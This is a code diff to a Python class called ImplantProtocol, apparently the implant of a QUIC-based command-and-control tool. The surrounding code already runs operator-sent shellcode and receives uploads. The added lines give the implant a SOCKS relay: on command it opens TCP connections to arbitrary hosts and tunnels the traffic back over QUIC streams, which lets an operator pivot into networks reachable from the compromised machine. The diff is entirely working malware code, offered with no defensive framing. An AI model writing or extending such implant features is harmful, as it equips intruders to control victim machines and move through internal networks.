@@ -54,6 +54,7 @@ class ImplantProtocol(QuicConnectionProtocol):
         self.cwd = os.getcwd()
         self.upload = None
         self._done = asyncio.Event()
+        self.socks_relays = {{}}
 
     def connection_made(self, transport):
         super().connection_made(transport)
@@ -65,6 +66,10 @@ class ImplantProtocol(QuicConnectionProtocol):
         if not isinstance(event, StreamDataReceived):
             return
         if event.stream_id != self.stream_id:
+            if event.stream_id in self.socks_relays:
+                asyncio.create_task(
+                    self._socks_stream_in(event.stream_id, event.data, event.end_stream)
+                )
             return
         if self.upload is not None:
             self._recv_upload(event.data)
@@ -121,6 +126,13 @@ class ImplantProtocol(QuicConnectionProtocol):
                     self._send_raw(chunk)
             return
 
+        if cmd.startswith("~socks~|open|"):
+            parts = cmd.split("|")
+            if len(parts) >= 5:
+                rid, host, port = parts[2], parts[3], parts[4]
+                asyncio.create_task(self._socks_open(rid, host, int(port)))
+            return
+
         if cmd.startswith("exec_shellcode "):
             hexcode = cmd.split(" ", 1)[1].strip()
             try:
@@ -165,6 +177,51 @@ class ImplantProtocol(QuicConnectionProtocol):
             self._send(out.rstrip())
         except Exception as exc:
             self._send(f"ERROR:{{exc}}")
+
+    async def _socks_open(self, rid, host, port):
+        try:
+            reader, writer = await asyncio.open_connection(host, int(port))
+            sid = self._quic.get_next_available_stream_id(is_unidirectional=False)
+            self.socks_relays[sid] = (reader, writer)
+            self._send(f"SOCKS_OPEN|{{rid}}|{{sid}}")
+            asyncio.create_task(self._socks_tcp_to_quic(sid, reader))
+        except Exception as exc:
+            self._send(f"SOCKS_FAIL|{{rid}}|{{exc}}")
+
+    async def _socks_tcp_to_quic(self, sid, reader):
+        try:
+            while True:
+                data = await reader.read(8192)
+                if not data:
+                    break
+                self._quic.send_stream_data(sid, data, end_stream=False)
+                self.transmit()
+        except Exception:
+            pass
+        finally:
+            try:
+                self._quic.send_stream_data(sid, b"", end_stream=True)
+                self.transmit()
+            except Exception:
+                pass
+            relay = self.socks_relays.pop(sid, None)
+            if relay:
+                relay[1].close()
+
+    async def _socks_stream_in(self, sid, data, end_stream):
+        relay = self.socks_relays.get(sid)
+        if not relay:
+            return
+        writer = relay[1]
+        try:
+            if data:
+                writer.write(data)
+                await writer.drain()
+            if end_stream:
+                writer.close()
+                self.socks_relays.pop(sid, None)
+        except Exception:
+            self.socks_relays.pop(sid, None)
 
     def _recv_upload(self, data: bytes):
         state = self.upload
